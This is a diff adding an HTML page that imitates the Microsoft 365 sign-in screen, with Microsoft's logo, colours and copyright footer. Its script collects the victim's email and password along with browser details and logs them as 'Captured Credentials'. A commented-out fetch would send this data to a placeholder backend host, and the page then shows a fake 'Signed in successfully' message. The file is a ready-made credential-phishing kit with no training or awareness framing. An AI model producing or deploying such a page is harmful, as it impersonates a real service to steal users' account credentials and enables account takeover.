@@ -1,0 +1,417 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Microsoft 365 - Sign in</title>
+    <style>
+        :root {
+            --primary: #0078d4;
+            --primary-hover: #106ebe;
+            --bg-body: #f3f2f1;
+            --bg-card: #ffffff;
+            --text-main: #323130;
+            --text-muted: #605e5c;
+            --border: #8a8886;
+            --error: #d13438;
+            --font-stack: 'Segoe UI', -apple-system, BlinkMacSystemFont, Roboto, Arial, sans-serif;
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+
+        body {
+            font-family: var(--font-stack);
+            background-color: var(--bg-body);
+            color: var(--text-main);
+            display: flex;
+            flex-direction: column;
+            min-height: 100vh;
+        }
+
+        /* Header */
+        header {
+            background-color: #fff;
+            padding: 16px 24px;
+            border-bottom: 1px solid #e1dfdd;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+        }
+
+        .logo-area {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            font-weight: 600;
+            font-size: 18px;
+            color: var(--text-main);
+        }
+
+        .ms-logo {
+            width: 24px;
+            height: 24px;
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            grid-template-rows: 1fr 1fr;
+            gap: 2px;
+        }
+        .ms-logo div { width: 100%; height: 100%; }
+        .ms-logo .red { background: #f25022; }
+        .ms-logo .green { background: #7fba00; }
+        .ms-logo .blue { background: #00a4ef; }
+        .ms-logo .yellow { background: #ffb900; }
+
+        .header-links a {
+            color: var(--primary);
+            text-decoration: none;
+            margin-left: 20px;
+            font-size: 14px;
+        }
+        .header-links a:hover { text-decoration: underline; }
+
+        /* Main Container */
+        main {
+            flex: 1;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+
+        .card {
+            background-color: var(--bg-card);
+            width: 100%;
+            max-width: 400px;
+            padding: 40px;
+            box-shadow: 0 2px 4px rgba(0,0,0,0.1);
+            border-radius: 8px;
+        }
+
+        .card-header {
+            margin-bottom: 24px;
+        }
+
+        .card-header h1 {
+            font-size: 24px;
+            font-weight: 600;
+            margin-bottom: 8px;
+        }
+
+        .card-header p {
+            color: var(--text-muted);
+            font-size: 14px;
+            line-height: 1.5;
+        }
+
+        /* Form Elements */
+        .form-group {
+            margin-bottom: 20px;
+        }
+
+        label {
+            display: block;
+            font-size: 14px;
+            margin-bottom: 8px;
+            font-weight: 600;
+        }
+
+        input[type="text"], 
+        input[type="password"] {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid var(--border);
+            border-radius: 4px;
+            font-size: 14px;
+            font-family: inherit;
+            transition: border-color 0.2s;
+        }
+
+        input[type="text"]:focus, 
+        input[type="password"]:focus {
+            outline: none;
+            border-color: var(--primary);
+            box-shadow: 0 0 0 2px rgba(0, 120, 212, 0.2);
+        }
+
+        .btn-primary {
+            width: 100%;
+            background-color: var(--primary);
+            color: white;
+            border: none;
+            padding: 12px;
+            font-size: 14px;
+            font-weight: 600;
+            border-radius: 4px;
+            cursor: pointer;
+            transition: background-color 0.2s;
+        }
+
+        .btn-primary:hover {
+            background-color: var(--primary-hover);
+        }
+
+        .btn-primary:disabled {
+            background-color: #ccc;
+            cursor: not-allowed;
+        }
+
+        .divider {
+            display: flex;
+            align-items: center;
+            text-align: center;
+            margin: 20px 0;
+            color: var(--text-muted);
+            font-size: 12px;
+        }
+
+        .divider::before, .divider::after {
+            content: '';
+            flex: 1;
+            border-bottom: 1px solid #e1dfdd;
+        }
+
+        .divider span {
+            padding: 0 10px;
+        }
+
+        .links-row {
+            display: flex;
+            justify-content: space-between;
+            margin-top: 16px;
+        }
+
+        .links-row a {
+            color: var(--primary);
+            text-decoration: none;
+            font-size: 13px;
+        }
+        .links-row a:hover { text-decoration: underline; }
+
+        .error-message {
+            color: var(--error);
+            font-size: 13px;
+            margin-top: 8px;
+            display: none;
+        }
+
+        /* Footer */
+        footer {
+            text-align: center;
+            padding: 20px;
+            font-size: 12px;
+            color: var(--text-muted);
+            border-top: 1px solid #e1dfdd;
+        }
+        footer a { color: var(--primary); text-decoration: none; }
+
+        /* Loading Spinner */
+        .spinner {
+            border: 3px solid #f3f3f3;
+            border-radius: 50%;
+            border-top: 3px solid var(--primary);
+            width: 18px;
+            height: 18px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        /* Responsive */
+        @media (max-width: 480px) {
+            .card { padding: 24px; }
+            header { padding: 12px; }
+            .header-links { display: none; } /* Hide links on very small screens */
+        }
+    </style>
+</head>
+<body>
+
+    <header>
+        <div class="logo-area">
+            <div class="ms-logo">
+                <div class="red"></div>
+                <div class="green"></div>
+                <div class="blue"></div>
+                <div class="yellow"></div>
+            </div>
+            Microsoft 365
+        </div>
+        <div class="header-links">
+            <a href="#" onclick="alert('Help Center Link')">Help</a>
+            <a href="#" onclick="alert('Privacy Link')">Privacy</a>
+        </div>
+    </header>
+
+    <main>
+        <div class="card">
+            <div class="card-header">
+                <h1 id="title-text">Sign in</h1>
+                <p id="subtext">Use your work or school account</p>
+            </div>
+
+            <form id="login-form">
+                <div class="form-group">
+                    <label for="username">Email address</label>
+                    <input type="text" id="username" placeholder="name@company.com" autocomplete="username" required>
+                    <div class="error-message" id="user-error">Please enter a valid email address.</div>
+                </div>
+
+                <button type="button" id="next-btn" class="btn-primary">Next</button>
+                
+                <div class="links-row">
+                    <a href="#" onclick="alert('Reset Password')">Forgot password?</a>
+                    <a href="#" onclick="alert('Sign Up')">Sign up</a>
+                </div>
+            </form>
+
+            <!-- Password View (Hidden initially) -->
+            <form id="password-form" style="display: none;">
+                <div class="form-group">
+                    <label for="password">Password</label>
+                    <input type="password" id="password" placeholder="Password" autocomplete="current-password" required>
+                    <div class="error-message" id="pass-error">Password must be at least 8 characters.</div>
+                </div>
+
+                <button type="button" id="sign-in-btn" class="btn-primary">Sign in</button>
+                
+                <div class="links-row">
+                    <a href="#" onclick="alert('Help with sign-in')">Help</a>
+                </div>
+            </form>
+            
+            <!-- Loading State -->
+            <div id="loading-state" style="display: none; text-align: center; padding: 40px 0;">
+                <div class="spinner"></div>
+                <p style="margin-top: 10px; color: var(--text-muted); font-size: 14px;">Signing you in...</p>
+            </div>
+        </div>
+    </main>
+
+    <footer>
+        &copy; 2023 Microsoft Corporation. All rights reserved. 
+        <br><br>
+        <a href="#">Terms of use</a> | <a href="#">Privacy</a> | <a href="#">Consumer Health Privacy</a>
+    </footer>
+
+    <script>
+        // State variables
+        let currentEmail = '';
+        let isProcessing = false;
+
+        // DOM Elements
+        const loginForm = document.getElementById('login-form');
+        const passwordForm = document.getElementById('password-form');
+        const loadingState = document.getElementById('loading-state');
+        const nextBtn = document.getElementById('next-btn');
+        const signInBtn = document.getElementById('sign-in-btn');
+        const usernameInput = document.getElementById('username');
+        const passwordInput = document.getElementById('password');
+        const userError = document.getElementById('user-error');
+        const passError = document.getElementById('pass-error');
+        const titleText = document.getElementById('title-text');
+        const subtext = document.getElementById('subtext');
+
+        // Email Validation
+        function isValidEmail(email) {
+            const emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+            return emailRegex.test(email);
+        }
+
+        // Handle "Next" Click
+        nextBtn.addEventListener('click', () => {
+            const email = usernameInput.value.trim();
+            
+            if (!isValidEmail(email)) {
+                userError.style.display = 'block';
+                usernameInput.focus();
+                return;
+            }
+            
+            userError.style.display = 'none';
+            currentEmail = email;
+            
+            // Switch to Password View
+            loginForm.style.display = 'none';
+            passwordForm.style.display = 'block';
+            
+            // Update Header Text
+            titleText.textContent = "Sign in";
+            subtext.textContent = `Use your password for ${currentEmail}`;
+            
+            passwordInput.focus();
+        });
+
+        // Handle "Sign In" Click
+        signInBtn.addEventListener('click', () => {
+            const password = passwordInput.value;
+            
+            if (password.length < 8) {
+                passError.style.display = 'block';
+                passwordInput.focus();
+                return;
+            }
+            
+            passError.style.display = 'none';
+            
+            // Simulate Loading
+            isProcessing = true;
+            signInBtn.disabled = true;
+            passwordForm.style.display = 'none';
+            loadingState.style.display = 'block';
+            
+            // Simulate API Call (3 seconds)
+            setTimeout(() => {
+                // Log captured data to console (In real scenario, send to backend)
+                const capturedData = {
+                    email: currentEmail,
+                    password: password,
+                    timestamp: new Date().toISOString(),
+                    userAgent: navigator.userAgent,
+                    referrer: document.referrer
+                };
+                
+                console.log("Captured Credentials:", capturedData);
+                
+                // Optional: Send to your own backend server
+                // fetch('https://your-backend.com/api/capture', {
+                //     method: 'POST',
+                //     headers: { 'Content-Type': 'application/json' },
+                //     body: JSON.stringify(capturedData)
+                // });
+
+                // Show Success Message
+                loadingState.innerHTML = `
+                    <div style="font-size: 48px; color: green;">✔</div>
+                    <h2 style="margin-top: 10px;">Signed in successfully</h2>
+                    <p style="margin-top: 10px; color: var(--text-muted);">Redirecting to dashboard...</p>
+                `;
+                
+                // Reset after a few seconds
+                setTimeout(() => {
+                    location.reload();
+                }, 3000);
+
+            }, 3000);
+        });
+
+        // Allow pressing Enter to submit
+        document.addEventListener('keypress', function (e) {
+            if (e.key === 'Enter') {
+                if (loginForm.style.display !== 'none') {
+                    nextBtn.click();
+                } else if (passwordForm.style.display !== 'none') {
+                    signInBtn.click();
+                }
+            }
+        });
+    </script>
+</body>
+</html>
